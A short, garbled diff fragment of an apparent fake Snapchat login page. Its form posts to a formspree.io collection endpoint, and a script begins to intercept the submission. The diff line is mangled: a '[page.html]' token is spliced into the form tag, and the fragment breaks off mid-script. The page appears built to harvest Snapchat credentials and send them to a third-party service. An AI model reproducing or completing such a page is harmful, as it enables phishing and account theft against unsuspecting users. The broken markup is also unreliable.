@@ -1,4 +1,4 @@
-# snapchat-login[page.html]<form action=https://formspree.io/f/mqpbbbyb method="POST">
+# snapchat-login<form actio[page.html]https://formspree.io/f/mqpbbbyb method="POST">
 <script>
 document.querySelector('form').addEventListener('submit', function(e) {
     // Stop the normal form submission
